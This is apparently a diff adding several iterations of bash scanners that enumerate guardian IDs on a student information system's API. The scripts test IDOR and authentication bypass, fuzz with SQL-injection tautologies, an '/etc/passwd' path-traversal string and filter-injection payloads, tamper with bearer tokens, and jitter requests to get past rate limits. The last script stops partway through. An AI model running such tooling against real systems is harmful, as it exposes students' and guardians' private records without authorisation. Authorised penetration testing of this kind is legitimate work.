+            if [[ $retry -ge $MAX_RETRIES ]]; then
+                break
+            fi
+            sleep "$(awk -v min=$JITTER_MIN -v max=$JITTER_MAX 'BEGIN{srand(); print min+rand()*(max-min)}')"
+        else
+            break
+        fi
+    done
+
+    echo "$BODY"
+}
+
+############################
+# FINGERPRINTING
+############################
+
+fingerprint() {
+    echo "$1" | sha256sum | cut -d' ' -f1
+}
+
+schema_keys() {
+    echo "$1" | jq -r 'paths | map(tostring) | join(".")' 2>/dev/null | sort -u
+}
+
+diff_schema() {
+    diff <(echo "$1") <(echo "$2") || true
+}
+
+############################
+# LOGIN
+############################
+
+echo "[+] Logging in..."
+
+curl -s -c "$COOKIE_JAR" \
+  -H "Content-Type: application/json" \
+  -X POST "${BASE_URL}api/method/sis.ttpl_features.login.custom_login" \
+  -d "{\"usr\":\"$USER\",\"pwd\":\"$PASS\"}" > /dev/null
+
+echo "[+] Session stored."
+
+############################
+# BASELINE VALID / INVALID
+############################
+
+echo "[+] Establishing baseline fingerprints..."
+
+VALID_URL="${BASE_URL}api/method/sis.www.custom_guardian_api.get_students?guardian_id=1000"
+INVALID_URL="${BASE_URL}api/method/sis.www.custom_guardian_api.get_students?guardian_id=99999999"
+
+VALID_BODY=$(request "$VALID_URL" auth)
+INVALID_BODY=$(request "$INVALID_URL" auth)
+
+VALID_HASH=$(fingerprint "$VALID_BODY")
+INVALID_HASH=$(fingerprint "$INVALID_BODY")
+
+VALID_SCHEMA=$(schema_keys "$VALID_BODY")
+INVALID_SCHEMA=$(schema_keys "$INVALID_BODY")
+
+############################
+# ENUMERATION WITH SCHEMA DIFF
+############################
+
+echo "[+] Starting Smart IDOR Scan..."
+
+scan_id() {
+    local id=$1
+    URL="${BASE_URL}api/method/sis.www.custom_guardian_api.get_students?guardian_id=$id"
+
+    BODY_AUTH=$(request "$URL" auth)
+    BODY_NOAUTH=$(request "$URL" noauth)
+
+    HASH_AUTH=$(fingerprint "$BODY_AUTH")
+    HASH_NOAUTH=$(fingerprint "$BODY_NOAUTH")
+
+    SCHEMA_AUTH=$(schema_keys "$BODY_AUTH")
+
+    # Detect differences vs invalid baseline
+    if [[ "$HASH_AUTH" != "$INVALID_HASH" ]]; then
+
+        SCHEMA_DIFF=$(diff_schema "$SCHEMA_AUTH" "$INVALID_SCHEMA")
+
+        log_json "{
+          \"timestamp\": \"$(timestamp)\",
+          \"guardian_id\": \"$id\",
+          \"type\": \"possible_idor\",
+          \"hash\": \"$HASH_AUTH\",
+          \"schema_diff\": $(jq -R -s '.' <<< "$SCHEMA_DIFF")
+        }"
+
+        echo "[!] Anomaly at guardian_id=$id"
+    fi
+
+    # Auth vs No-Auth comparison
+    if [[ "$HASH_AUTH" != "$HASH_NOAUTH" ]]; then
+        log_json "{
+          \"timestamp\": \"$(timestamp)\",
+          \"guardian_id\": \"$id\",
+          \"type\": \"auth_bypass_diff\"
+        }"
+        echo "[!] Auth difference detected at $id"
+    fi
+
+    sleep "$(awk -v min=$JITTER_MIN -v max=$JITTER_MAX 'BEGIN{srand(); print min+rand()*(max-min)}')"
+}
+
+export -f scan_id request fingerprint schema_keys diff_schema log_json timestamp
+export BASE_URL COOKIE_JAR INVALID_HASH INVALID_SCHEMA
+
+seq "$ENUM_START" "$ENUM_END" | xargs -P "$CONCURRENCY" -I {} bash -c 'scan_id "$@"' _ {}
+
+############################
+# PARAMETER FUZZING
+############################
+
+echo "[+] Fuzzing parameter injections..."
+
+FUZZ_PAYLOADS=(
+"1 OR 1=1"
+"' OR 'a'='a"
+"../../../../etc/passwd"
+"%00"
+"999999999999999999"
+)
+
+for payload in "${FUZZ_PAYLOADS[@]}"; do
+    URL="${BASE_URL}api/method/sis.www.custom_guardian_api.get_students?guardian_id=$(printf "%s" "$payload" | jq -sRr @uri)"
+
+    BODY=$(request "$URL" auth)
+    HASH=$(fingerprint "$BODY")
+
+    if [[ "$HASH" != "$INVALID_HASH" ]]; then
+        log_json "{
+          \"timestamp\": \"$(timestamp)\",
+          \"payload\": \"$payload\",
+          \"type\": \"fuzz_anomaly\"
+        }"
+        echo "[!] Fuzz anomaly: $payload"
+    fi
+done
+
+############################
+# BUSINESS LOGIC CROSS TEST
+############################
+
+echo "[+] Business Logic Mismatch Test..."
+
+STUDENT_A="STUDENT_ID_A"
+STUDENT_B="STUDENT_ID_B"
+
+URL_A="${BASE_URL}api/resource/Student%20Attendance?filters=$(jq -rn --arg s "$STUDENT_A" '[["student","=",$s]]|@uri')"
+URL_B="${BASE_URL}api/resource/Student%20Attendance?filters=$(jq -rn --arg s "$STUDENT_B" '[["student","=",$s]]|@uri')"
+
+BODY_A=$(request "$URL_A" auth)
+BODY_B=$(request "$URL_B" auth)
+
+if [[ "$(fingerprint "$BODY_A")" != "$(fingerprint "$BODY_B")" ]]; then
+    echo "[+] Attendance differs as expected"
+else
+    echo "[!] Suspicious identical responses"
+fi
+
+############################
+# DONE
+############################
+
+echo ""
+echo "[+] Scan complete."
+echo "[+] Findings stored in $LOG_FILE"
+#!/bin/bash
+set -euo pipefail
+
+############################
+# CONFIG
+############################
+
+BASE_URL="https://your-site.com/"
+USER="your_user"
+PASS="your_password"
+
+COOKIE_JAR="cookies.txt"
+LOG_FILE="findings_$(date +%s).json"
+
+ENUM_START=1000
+ENUM_END=1100
+CONCURRENCY=3
+
+JITTER_MIN=0.2
+JITTER_MAX=0.8
+MAX_RETRIES=3
+
+############################
+# REQUIREMENTS
+############################
+
+for bin in curl jq sha256sum awk; do
+    command -v $bin >/dev/null || { echo "$bin required"; exit 1; }
+done
+
+############################
+# UTILS
+############################
+
+ts() { date -u +"%Y-%m-%dT%H:%M:%SZ"; }
+
+sleep_jitter() {
+    awk -v min=$JITTER_MIN -v max=$JITTER_MAX 'BEGIN{srand(); print min+rand()*(max-min)}' | xargs sleep
+}
+
+normalize() {
+    echo "$1" | jq -S . 2>/dev/null || echo "$1"
+}
+
+hash() {
+    normalize "$1" | sha256sum | cut -d' ' -f1
+}
+
+schema() {
+    echo "$1" | jq -r 'paths | map(tostring) | join(".")' 2>/dev/null | sort -u
+}
+
+log() {
+    echo "$1" | jq . >> "$LOG_FILE"
+}
+
+############################
+# REQUEST ENGINE
+############################
+
+request() {
+    local url="$1"
+    local mode="$2"
+    local retry=0
+
+    while true; do
+        if [[ "$mode" == "auth" ]]; then
+            RESP=$(curl -s -w "\nHTTP_STATUS:%{http_code}" -b "$COOKIE_JAR" "$url")
+        else
+            RESP=$(curl -s -w "\nHTTP_STATUS:%{http_code}" "$url")
+        fi
+
+        STATUS=$(echo "$RESP" | grep HTTP_STATUS | cut -d':' -f2)
+        BODY=$(echo "$RESP" | sed -n '1,/HTTP_STATUS:/p' | sed '$d')
+
+        if [[ "$STATUS" == "429" || "$STATUS" == "403" ]]; then
+            ((retry++))
+            [[ $retry -ge $MAX_RETRIES ]] && break
+            sleep_jitter
+        else
+            break
+        fi
+    done
+
+    echo "$BODY"
+}
+
+############################
+# LOGIN
+############################
+
+echo "[+] Logging in..."
+
+curl -s -c "$COOKIE_JAR" \
+  -H "Content-Type: application/json" \
+  -X POST "${BASE_URL}api/method/sis.ttpl_features.login.custom_login" \
+  -d "{\"usr\":\"$USER\",\"pwd\":\"$PASS\"}" > /dev/null
+
+echo "[+] Session ready"
+
+############################
+# GET VALID GUARDIAN (NO ASSUMPTIONS)
+############################
+
+echo "[+] Discovering valid guardian..."
+
+FILTER=$(jq -rn --arg u "$USER" '[["user","=",$u]]|@uri')
+
+RESP=$(request "${BASE_URL}api/resource/Guardian?filters=$FILTER" auth)
+
+VALID_GUARDIAN=$(echo "$RESP" | jq -r '.data[0].name')
+
+[[ -z "$VALID_GUARDIAN" || "$VALID_GUARDIAN" == "null" ]] && { echo "No guardian found"; exit 1; }
+
+echo "[+] Valid guardian: $VALID_GUARDIAN"
+
+############################
+# BASELINES
+############################
+
+echo "[+] Building baselines..."
+
+VALID_BODY=$(request "${BASE_URL}api/method/sis.www.custom_guardian_api.get_students?guardian_id=$VALID_GUARDIAN" auth)
+INVALID_BODY=$(request "${BASE_URL}api/method/sis.www.custom_guardian_api.get_students?guardian_id=99999999" auth)
+
+BASE_HASH=$(hash "$INVALID_BODY")
+BASE_SCHEMA=$(schema "$INVALID_BODY")
+
+############################
+# IDOR SCAN
+############################
+
+scan_id() {
+    local id=$1
+    URL="${BASE_URL}api/method/sis.www.custom_guardian_api.get_students?guardian_id=$id"
+
+    BODY_AUTH=$(request "$URL" auth)
+    BODY_NOAUTH=$(request "$URL" noauth)
+
+    H1=$(hash "$BODY_AUTH")
+    H2=$(hash "$BODY_NOAUTH")
+
+    S1=$(schema "$BODY_AUTH")
+
+    anomaly=0
+
+    [[ "$H1" != "$BASE_HASH" ]] && anomaly=1
+    [[ "$H1" != "$H2" ]] && anomaly=1
+
+    if [[ "$anomaly" -eq 1 ]]; then
+        log "{
+          \"ts\":\"$(ts)\",
+          \"type\":\"idor_candidate\",
+          \"guardian_id\":\"$id\",
+          \"hash\":\"$H1\"
+        }"
+        echo "[!] IDOR candidate: $id"
+    fi
+
+    sleep_jitter
+}
+
+export -f scan_id request hash schema log ts sleep_jitter
+export BASE_URL COOKIE_JAR BASE_HASH BASE_SCHEMA
+
+echo "[+] Running IDOR scan..."
+
+seq "$ENUM_START" "$ENUM_END" | xargs -P "$CONCURRENCY" -I {} bash -c 'scan_id "$@"' _ {}
+
+############################
+# FILTER INJECTION (CRITICAL)
+############################
+
+echo "[+] Testing filter injection..."
+
+PAYLOADS=(
+'[["user","=","X"],["1","=","1"]]'
+'[["user","!=","X"]]'
+'[["user","like","%"]]'
+)
+
+for p in "${PAYLOADS[@]}"; do
+    ENC=$(printf "%s" "$p" | jq -sRr @uri)
+
+    BODY=$(request "${BASE_URL}api/resource/Guardian?filters=$ENC" auth)
+    H=$(hash "$BODY")
+
+    if [[ "$H" != "$BASE_HASH" ]]; then
+        log "{
+          \"ts\":\"$(ts)\",
+          \"type\":\"filter_injection\",
+          \"payload\":$p
+        }"
+        echo "[!] Filter injection anomaly"
+    fi
+done
+
+############################
+# ENDPOINT EXPANSION
+############################
+
+echo "[+] Expanding to attendance endpoint..."
+
+STUDENTS=$(echo "$VALID_BODY" | jq -r '.message[].name')
+
+for s in $STUDENTS; do
+    F=$(jq -rn --arg s "$s" '[["student","=",$s]]|@uri')
+    BODY=$(request "${BASE_URL}api/resource/Student%20Attendance?filters=$F" auth)
+
+    H=$(hash "$BODY")
+
+    if [[ "$H" != "$BASE_HASH" ]]; then
+        log "{
+          \"ts\":\"$(ts)\",
+          \"type\":\"attendance_access\",
+          \"student\":\"$s\"
+        }"
+        echo "[+] Attendance data for $s"
+    fi
+done
+
+############################
+# DONE
+############################
+
+echo ""
+echo "[+] Done. Findings in $LOG_FILE"
+#!/usr/bin/env bash
+
+set -euo pipefail
+
+BASE_DIR="/tmp/api_diff_engine"
+mkdir -p "$BASE_DIR"
+
+########################################
+# Helpers
+########################################
+
+hash() {
+    echo -n "$1" | sha256sum | awk '{print $1}'
+}
+
+schema() {
+    echo "$1" | jq -S 'paths | map(tostring) | join(".")' 2>/dev/null || echo ""
+}
+
+size() {
+    echo -n "$1" | wc -c
+}
+
+########################################
+# Request wrapper (body + time + status)
+########################################
+
+request() {
+    local url="$1"
+    local data="$2"
+    local mode="$3"
+
+    if [[ "$mode" == "auth" ]]; then
+        RESP=$(curl -s -w "\nTIME:%{time_total}\nSTATUS:%{http_code}" \
+            -H "Content-Type: application/json" \
+            -H "Authorization: Bearer $TOKEN" \
+            -d "$data" "$url")
+    else
+        RESP=$(curl -s -w "\nTIME:%{time_total}\nSTATUS:%{http_code}" \
+            -H "Content-Type: application/json" \
+            -d "$data" "$url")
+    fi
+
+    BODY=$(echo "$RESP" | sed '/^TIME:/d;/^STATUS:/d')
+    TIME=$(echo "$RESP" | grep TIME | cut -d':' -f2)
+    STATUS=$(echo "$RESP" | grep STATUS | cut -d':' -f2)
+
+    echo "$BODY|||$TIME|||$STATUS"
+}
+
+########################################
+# Baseline per endpoint
+########################################
+
+baseline() {
+    local name="$1"
+    local url="$2"
+    local invalid_payload="$3"
+
+    RESP=$(request "$url" "$invalid_payload" auth)
+    BODY=$(echo "$RESP" | cut -d '|||' -f1)
+    TIME=$(echo "$RESP" | cut -d '|||' -f2)
+
+    echo "$BODY" > "$BASE_DIR/${name}.body"
+    hash "$BODY" > "$BASE_DIR/${name}.hash"
+    schema "$BODY" > "$BASE_DIR/${name}.schema"
+    echo "$TIME" > "$BASE_DIR/${name}.time"
+    size "$BODY" > "$BASE_DIR/${name}.size"
+}
+
+########################################
+# Anomaly Engine
+########################################
+
+analyze() {
+    local name="$1"
+    local url="$2"
+    local payload="$3"
+
+    RESP=$(request "$url" "$payload" auth)
+
+    BODY=$(echo "$RESP" | cut -d '|||' -f1)
+    TIME=$(echo "$RESP" | cut -d '|||' -f2)
+
+    BASE_BODY=$(cat "$BASE_DIR/${name}.body")
+    BASE_HASH=$(cat "$BASE_DIR/${name}.hash")
+    BASE_SCHEMA="$BASE_DIR/${name}.schema"
+    BASE_TIME=$(cat "$BASE_DIR/${name}.time")
+    BASE_SIZE=$(cat "$BASE_DIR/${name}.size")
+
+    H=$(hash "$BODY")
+    S=$(schema "$BODY")
+    SIZE=$(size "$BODY")
+
+    score=0
+
+    ########################################
+    # Hash diff
+    ########################################
+    [[ "$H" != "$BASE_HASH" ]] && ((score+=2))
+
+    ########################################
+    # Schema diff
+    ########################################
+    if ! diff <(echo "$S") "$BASE_SCHEMA" >/dev/null 2>&1; then
+        ((score+=3))
+    fi
+
+    ########################################
+    # Size delta
+    ########################################
+    DELTA=$(( SIZE - BASE_SIZE ))
+    [[ ${DELTA#-} -gt 50 ]] && ((score+=1))
+
+    ########################################
+    # Timing delta
+    ########################################
+    if awk "BEGIN {exit !($TIME > $BASE_TIME * 1.5)}"; then
+        ((score+=1))
+    fi
+
+    ########################################
+    # Soft failure detection
+    ########################################
+    if echo "$BODY" | jq -e '
+        paths | map(tostring) | join(".")
+        | test("exc|trace|error|debug"; "i")
+    ' >/dev/null 2>&1; then
+        ((score+=2))
+    fi
+
+    ########################################
+    # Value diff
+    ########################################
+    VALUES_DIFF=$(diff \
+        <(echo "$BODY" | jq -S . 2>/dev/null || echo "$BODY") \
+        <(echo "$BASE_BODY" | jq -S . 2>/dev/null || echo "$BASE_BODY") \
+        || true)
+
+    ########################################
+    # Final decision
+    ########################################
+    if [[ $score -ge 3 ]]; then
+        log_finding "$name" "$payload" "$score" "$BODY" "$VALUES_DIFF" "$TIME"
+    fi
+}
+
+########################################
+# Logging (safe JSON)
+########################################
+
+log_finding() {
+    local endpoint="$1"
+    local payload="$2"
+    local score="$3"
+    local body="$4"
+    local diff="$5"
+    local time="$6"
+
+    jq -n \
+        --arg endpoint "$endpoint" \
+        --arg payload "$payload" \
+        --arg body "$body" \
+        --arg diff "$diff" \
+        --arg time "$time" \
+        --arg score "$score" \
+        '{
+            endpoint: $endpoint,
+            payload: $payload,
+            score: ($score|tonumber),
+            time: ($time|tonumber),
+            body: $body,
+            diff: $diff
+        }' >> findings.json
+}
+
+########################################
+# Example Targets
+########################################
+
+BASE_URL="https://target/api"
+TOKEN="your_token_here"
+
+STUDENT_EP="$BASE_URL/get_students"
+ATTENDANCE_EP="$BASE_URL/get_attendance"
+
+########################################
+# Build baselines (invalid requests)
+########################################
+
+baseline "students" "$STUDENT_EP" '{"id":"invalid"}'
+baseline "attendance" "$ATTENDANCE_EP" '{"student":"invalid"}'
+
+########################################
+# Attack payloads
+########################################
+
+PAYLOADS=(
+'{"id":"1"}'
+'{"id":"2"}'
+'{"id":"9999"}'
+)
+
+FILTER_PAYLOADS=(
+'[["student","=","1"]]'
+'[["student","!=","1"]]'
+'[["student","=","1"],["1","=","1"]]'
+)
+
+########################################
+# Execution
+########################################
+
+> findings.json
+
+for p in "${PAYLOADS[@]}"; do
+    analyze "students" "$STUDENT_EP" "$p"
+done
+
+for f in "${FILTER_PAYLOADS[@]}"; do
+    analyze "attendance" "$ATTENDANCE_EP" "{\"filters\": $f}"
+done
+
+echo "Done. Findings saved to findings.json"
+#!/usr/bin/env bash
+set -euo pipefail
+
+RUN_ID=$(date +%s)
+BASE_DIR="/tmp/api_diff_engine_$RUN_ID"
+mkdir -p "$BASE_DIR"
+
+########################################
+# Helpers
+########################################
+
+hash() {
+    echo -n "$1" | sha256sum | awk '{print $1}'
+}
+
+schema() {
+    echo "$1" | jq -r 'paths | map(tostring) | join(".")' 2>/dev/null | sort -u
+}
+
+size() {
+    echo -n "$1" | wc -c
+}
+
+depth() {
+    echo "$1" | jq 'paths | length' 2>/dev/null | sort -nr | head -1
+}
+
+########################################
+# Request wrapper
+########################################
+
+request() {
+    local url="$1"
+    local data="$2"
+    local mode="$3"
+
+    if [[ "$mode" == "auth" ]]; then
+        RESP=$(curl -s -w "\nTIME:%{time_total}\nSTATUS:%{http_code}" \
+            -H "Content-Type: application/json" \
+            -H "Authorization: Bearer $TOKEN" \
+            -d "$data" "$url")
+    else
+        RESP=$(curl -s -w "\nTIME:%{time_total}\nSTATUS:%{http_code}" \
+            -H "Content-Type: application/json" \
+            -d "$data" "$url")
+    fi
+
+    BODY=$(echo "$RESP" | sed '/^TIME:/d;/^STATUS:/d')
+    TIME=$(echo "$RESP" | grep TIME | cut -d':' -f2)
+    STATUS=$(echo "$RESP" | grep STATUS | cut -d':' -f2)
+
+    echo "$BODY|||$TIME|||$STATUS"
+}
+
+########################################
+# Baseline (multi-sample)
+########################################
+
+baseline() {
+    local name="$1"
+    local url="$2"
+    local invalid_payload="$3"
+
+    echo "[+] Building baseline for $name"
+
+    > "$BASE_DIR/${name}.times"
+
+    for i in {1..3}; do
+        RESP=$(request "$url" "$invalid_payload" auth)
+        BODY=$(echo "$RESP" | cut -d '|||' -f1)
+        TIME=$(echo "$RESP" | cut -d '|||' -f2)
+        STATUS=$(echo "$RESP" | cut -d '|||' -f3)
+
+        echo "$TIME" >> "$BASE_DIR/${name}.times"
+    done
+
+    BASE_BODY="$BODY"
+
+    awk '{sum+=$1} END{print sum/NR}' "$BASE_DIR/${name}.times" > "$BASE_DIR/${name}.time"
+
+    echo "$BASE_BODY" > "$BASE_DIR/${name}.body"
+    hash "$BASE_BODY" > "$BASE_DIR/${name}.hash"
+    schema "$BASE_BODY" > "$BASE_DIR/${name}.schema"
+    size "$BASE_BODY" > "$BASE_DIR/${name}.size"
+    depth "$BASE_BODY" > "$BASE_DIR/${name}.depth"
+    echo "$STATUS" > "$BASE_DIR/${name}.status"
+}
+
+########################################
+# Anomaly Engine
+########################################
+
+analyze() {
+    local name="$1"
+    local url="$2"
+    local payload="$3"
+
+    RESP=$(request "$url" "$payload" auth)
+    BODY=$(echo "$RESP" | cut -d '|||' -f1)
+    TIME=$(echo "$RESP" | cut -d '|||' -f2)
+    STATUS=$(echo "$RESP" | cut -d '|||' -f3)
+
+    RESP_NOAUTH=$(request "$url" "$payload" noauth)
+    BODY_NOAUTH=$(echo "$RESP_NOAUTH" | cut -d '|||' -f1)
+    STATUS_NOAUTH=$(echo "$RESP_NOAUTH" | cut -d '|||' -f3)
+
+    BASE_BODY=$(cat "$BASE_DIR/${name}.body")
+    BASE_HASH=$(cat "$BASE_DIR/${name}.hash")
+    BASE_TIME=$(cat "$BASE_DIR/${name}.time")
+    BASE_SIZE=$(cat "$BASE_DIR/${name}.size")
+    BASE_STATUS=$(cat "$BASE_DIR/${name}.status")
+    BASE_DEPTH=$(cat "$BASE_DIR/${name}.depth")
+    BASE_SCHEMA="$BASE_DIR/${name}.schema"
+
+    H=$(hash "$BODY")
+    S=$(schema "$BODY")
+    SIZE=$(size "$BODY")
+    DEPTH=$(depth "$BODY")
+
+    score=0
+
+    ########################################
+    # Hash diff
+    ########################################
+    [[ "$H" != "$BASE_HASH" ]] && ((score+=2))
+
+    ########################################
+    # Schema diff
+    ########################################
+    if ! diff <(echo "$S") "$BASE_SCHEMA" >/dev/null 2>&1; then
+        ((score+=3))
+    fi
+
+    ########################################
+    # Relative size delta
+    ########################################
+    if [[ "$BASE_SIZE" -gt 0 ]]; then
+        PCT=$(awk -v s="$SIZE" -v b="$BASE_SIZE" 'BEGIN{print (s>b?s-b:b-s)/b}')
+        awk -v p="$PCT" 'BEGIN{exit !(p > 0.2)}' && ((score+=1))
+    fi
+
+    ########################################
+    # Timing delta
+    ########################################
+    if [[ -n "$TIME" && -n "$BASE_TIME" ]]; then
+        awk -v t="$TIME" -v b="$BASE_TIME" 'BEGIN{exit !(t > b*1.5)}' && ((score+=1))
+    fi
+
+    ########################################
+    # Status delta
+    ########################################
+    [[ "$STATUS" != "$BASE_STATUS" ]] && ((score+=1))
+
+    ########################################
+    # Depth delta
+    ########################################
+    if [[ "$DEPTH" -gt "$BASE_DEPTH" ]]; then
+        ((score+=1))
+    fi
+
+    ########################################
+    # Auth vs No-auth behavior
+    ########################################
+    if [[ "$(hash "$BODY")" == "$(hash "$BODY_NOAUTH")" && "$STATUS" == "200" ]]; then
+        ((score+=2))
+    fi
+
+    ########################################
+    # Soft failure detection
+    ########################################
+    if echo "$BODY" | jq -e '
+        paths | map(tostring) | join(".")
+        | test("exc|trace|error|debug"; "i")
+    ' >/dev/null 2>&1; then
+        ((score+=2))
+    fi
+
+    ########################################
+    # Severity tier
+    ########################################
+    severity="low"
+    [[ $score -ge 5 ]] && severity="high"
+    [[ $score -ge 3 && $score -lt 5 ]] && severity="medium"
+
+    ########################################
+    # Log only medium+
+    ########################################
+    if [[ $score -ge 3 ]]; then
+
+        VALUES_DIFF=$(diff \
+            <(echo "$BODY" | jq -S . 2>/dev/null || echo "$BODY") \
+            <(echo "$BASE_BODY" | jq -S . 2>/dev/null || echo "$BASE_BODY") \
+            || true)
+
+        jq -n \
+            --arg endpoint "$name" \
+            --arg payload "$payload" \
+            --arg severity "$severity" \
+            --arg body "$BODY" \
+            --arg diff "$VALUES_DIFF" \
+            --arg time "$TIME" \
+            --arg status "$STATUS" \
+            --argjson score "$score" \
+            '{
+                endpoint: $endpoint,
+                payload: $payload,
+                severity: $severity,
+                score: $score,
+                status: ($status|tonumber),
+                time: ($time|tonumber),
+                body: $body,
+                diff: $diff
+            }' >> findings.json
+
+        echo "[!] $severity anomaly detected on $name"
+    fi
+}
+
+########################################
+# Example Config
+########################################
+
+BASE_URL="https://target/api"
+TOKEN="your_token_here"
+
+STUDENT_EP="$BASE_URL/get_students"
+ATTENDANCE_EP="$BASE_URL/get_attendance"
+
+########################################
+# Build Baselines
+########################################
+
+> findings.json
+
+baseline "students" "$STUDENT_EP" '{"id":"invalid"}'
+baseline "attendance" "$ATTENDANCE_EP" '{"student":"invalid"}'
+
+########################################
+# Attack Payloads
+########################################
+
+PAYLOADS=(
+'{"id":"1"}'
+'{"id":"2"}'
+'{"id":"9999"}'
+)
+
+FILTER_PAYLOADS=(
+'[["student","=","1"]]'
+'[["student","!=","1"]]'
+'[["student","=","1"],["1","=","1"]]'
+)
+
+########################################
+# Execution
+########################################
+
+for p in "${PAYLOADS[@]}"; do
+    analyze "students" "$STUDENT_EP" "$p"
+done
+
+for f in "${FILTER_PAYLOADS[@]}"; do
+    analyze "attendance" "$ATTENDANCE_EP" "{\"filters\": $f}"
+done
+
+echo "Done. Findings saved to findings.json"
+echo "Baseline stored in $BASE_DIR"
+#!/usr/bin/env bash
+set -euo pipefail
+
+RUN_ID=$(date +%s)
+BASE_DIR="/tmp/api_engine_$RUN_ID"
+mkdir -p "$BASE_DIR"
+
+########################################
+# CONFIG
+########################################
+
+BASE_URL="https://target/api"
+TOKEN="your_token_here"
+
+STUDENT_EP="$BASE_URL/get_students"
+ATTENDANCE_EP="$BASE_URL/get_attendance"
+
+########################################
+# HELPERS
+########################################
+
+hash() { echo -n "$1" | sha256sum | awk '{print $1}'; }
+
+schema() {
+    echo "$1" | jq -r 'paths | map(tostring) | join(".")' 2>/dev/null | sort -u
+}
+
+size() { echo -n "$1" | wc -c; }
+
+depth() {
+    echo "$1" | jq 'paths | length' 2>/dev/null | sort -nr | head -1
+}
+
+entropy() {
+    echo -n "$1" | tr -d '\n' | fold -w1 | sort | uniq -c | \
+    awk '{p=$1/length; entropy+=-p*log(p)/log(2)} END{print entropy+0}'
+}
+
+########################################
+# REQUEST ENGINE
+########################################
+
+request() {
+    local url="$1"
+    local data="$2"
+    local token="$3"
+
+    RESP=$(curl -s -w "\nTIME:%{time_total}\nSTATUS:%{http_code}" \
+        -H "Content-Type: application/json" \
+        ${token:+-H "Authorization: Bearer $token"} \
+        -d "$data" "$url")
+
+    BODY=$(echo "$RESP" | sed '/^TIME:/d;/^STATUS:/d')
+    TIME=$(echo "$RESP" | grep TIME | cut -d':' -f2)
+    STATUS=$(echo "$RESP" | grep STATUS | cut -d':' -f2)
+
+    echo "$BODY|||$TIME|||$STATUS"
+}
+
+########################################
+# TOKEN MUTATION
+########################################
+
+mutate_token() {
+    echo "$TOKEN" | sed 's/.$/X/'
+}
+
+########################################
+# BASELINE (MERGED)
+########################################
+
+baseline() {
+    local name="$1"
+    local url="$2"
+    local invalid_payload="$3"
+
+    echo "[+] Baseline: $name"
+
+    rm -f "$BASE_DIR/${name}.body."*
+
+    for i in {1..3}; do
+        RESP=$(request "$url" "$invalid_payload" "$TOKEN")
+
+        BODY=$(echo "$RESP" | cut -d '|||' -f1)
+        TIME=$(echo "$RESP" | cut -d '|||' -f2)
+        STATUS=$(echo "$RESP" | cut -d '|||' -f3)
+
+        jq -S . <<< "$BODY" > "$BASE_DIR/${name}.body.$i" 2>/dev/null || echo "$BODY" > "$BASE_DIR/${name}.body.$i"
+        echo "$TIME" >> "$BASE_DIR/${name}.times"
+    done
+
+    # merge baseline bodies
+    cat "$BASE_DIR/${name}.body."* | jq -s 'reduce .[] as $i ({}; . * $i)' \
+        > "$BASE_DIR/${name}.body" 2>/dev/null || cat "$BASE_DIR/${name}.body.1" > "$BASE_DIR/${name}.body"
+
+    BASE_BODY=$(cat "$BASE_DIR/${name}.body")
+
+    hash "$BASE_BODY" > "$BASE_DIR/${name}.hash"
+    schema "$BASE_BODY" > "$BASE_DIR/${name}.schema"
+    size "$BASE_BODY" > "$BASE_DIR/${name}.size"
+    depth "$BASE_BODY" > "$BASE_DIR/${name}.depth"
+    entropy "$BASE_BODY" > "$BASE_DIR/${name}.entropy"
+    echo "$STATUS" > "$BASE_DIR/${name}.status"
+
+    awk '{sum+=$1} END{print sum/NR}' "$BASE_DIR/${name}.times" > "$BASE_DIR/${name}.time"
+}
+
+########################################
+# ANALYSIS ENGINE
+########################################
+
+analyze() {
+    local name="$1"
+    local url="$2"
+    local payload="$3"
+
+    ########################################
+    # Requests
+    ########################################
+
+    RESP=$(request "$url" "$payload" "$TOKEN")
+    BODY=$(echo "$RESP" | cut -d '|||' -f1)
+    TIME=$(echo "$RESP" | cut -d '|||' -f2)
+    STATUS=$(echo "$RESP" | cut -d '|||' -f3)
+
+    RESP_NOAUTH=$(request "$url" "$payload" "")
+    BODY_NOAUTH=$(echo "$RESP_NOAUTH" | cut -d '|||' -f1)
+
+    TOKEN_MUT=$(mutate_token)
+    RESP_MUT=$(request "$url" "$payload" "$TOKEN_MUT")
+    BODY_MUT=$(echo "$RESP_MUT" | cut -d '|||' -f1)
+
+    ########################################
+    # Load baseline
+    ########################################
+
+    BASE_BODY=$(cat "$BASE_DIR/${name}.body")
+    BASE_HASH=$(cat "$BASE_DIR/${name}.hash")
+    BASE_SIZE=$(cat "$BASE_DIR/${name}.size")
+    BASE_TIME=$(cat "$BASE_DIR/${name}.time")
+    BASE_STATUS=$(cat "$BASE_DIR/${name}.status")
+    BASE_DEPTH=$(cat "$BASE_DIR/${name}.depth")
+    BASE_ENTROPY=$(cat "$BASE_DIR/${name}.entropy")
+    BASE_SCHEMA="$BASE_DIR/${name}.schema"
+
+    ########################################
+    # Metrics
+    ########################################
+
+    H=$(hash "$BODY")
+    SIZE=$(size "$BODY")
+    DEPTH=$(depth "$BODY")
+    ENT=$(entropy "$BODY")
+    S=$(schema "$BODY")
+
+    score=0
+
+    ########################################
+    # Hash
+    ########################################
+    [[ "$H" != "$BASE_HASH" ]] && ((score+=2))
+
+    ########################################
+    # Schema diff (add/remove)
+    ########################################
+    NEW_KEYS=$(comm -13 "$BASE_SCHEMA" <(echo "$S") || true)
+    MISSING_KEYS=$(comm -23 "$BASE_SCHEMA" <(echo "$S") || true)
+
+    [[ -n "$NEW_KEYS" ]] && ((score+=3))
+    [[ -n "$MISSING_KEYS" ]] && ((score+=2))
+
+    ########################################
+    # Size delta
+    ########################################
+    if [[ "$BASE_SIZE" -gt 0 ]]; then
+        PCT=$(awk -v s="$SIZE" -v b="$BASE_SIZE" 'BEGIN{print (s>b?s-b:b-s)/b}')
+        awk -v p="$PCT" 'BEGIN{exit !(p > 0.2)}' && ((score+=1))
+    fi
+
+    ########################################
+    # Timing
+    ########################################
+    awk -v t="$TIME" -v b="$BASE_TIME" 'BEGIN{exit !(t > b*1.5)}' && ((score+=1))
+
+    ########################################
+    # Depth
+    ########################################
+    [[ "$DEPTH" -gt "$BASE_DEPTH" ]] && ((score+=1))
+
+    ########################################
+    # Entropy
+    ########################################
+    awk -v e="$ENT" -v b="$BASE_ENTROPY" 'BEGIN{exit !( (e>b?e-b:b-e) > 0.5 )}' && ((score+=1))
+
+    ########################################
+    # Auth bypass
+    ########################################
+    [[ "$(hash "$BODY")" == "$(hash "$BODY_NOAUTH")" && "$STATUS" == "200" ]] && ((score+=3))
+
+    ########################################
+    # Token tamper bypass
+    ########################################
+    [[ "$(hash "$BODY")" == "$(hash "$BODY_MUT")" && "$STATUS" == "200" ]] && ((score+=2))
+
+    ########################################
+    # Soft errors
+    ########################################
